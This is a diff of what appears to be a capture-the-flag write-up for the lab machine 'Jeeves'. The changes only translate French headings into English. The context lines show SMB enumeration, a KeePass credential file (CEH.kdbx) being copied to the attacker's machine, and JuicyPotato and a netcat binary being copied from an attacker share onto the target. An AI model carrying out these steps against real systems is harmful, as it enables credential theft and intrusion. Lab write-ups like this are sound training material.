@@ -116,8 +116,8 @@ crackmapexec smb 10.10.10.63
 Outcome:
 
 * **OS** : Windows 10 Pro 10586 x64
-* **Nom de la machine** : JEEVES
-* **Domaine** : Jeeves
+* **Machine name**: JEEVES
+* **Domain**: Jeeves
 
 <figure><img src="../../../.gitbook/assets/image (906).png" alt=""><figcaption></figcaption></figure>
 
@@ -197,7 +197,7 @@ We create an SMB server from our Linux machine to transfer the file. For this we
 smbserver.py share $(pwd) -smb2support
 ```
 
-**Transfert depuis Windows**\
+**Transfer from Windows**\
 From Windows machine, we copy the **CEH.kdbx** file to our host machine:
 
 ```powershell
@@ -292,7 +292,7 @@ To exploit this vulnerability, we will use **JuicyPotato**, a well-known tool to
 smbserver.py share $(pwd) -smb2support
 ```
 
-**Transfert des Fichiers vers la Machine Cible** en utilisant `Invoke-WebRequest`:
+**Transfer files to the target machine** using `Invoke-WebRequest`:
 
 <pre class="language-powershell"><code class="lang-powershell"><strong>copy \\10.10.14.9\share\JP.exe
 </strong>copy \\10.10.14.9\share\nc64.exe
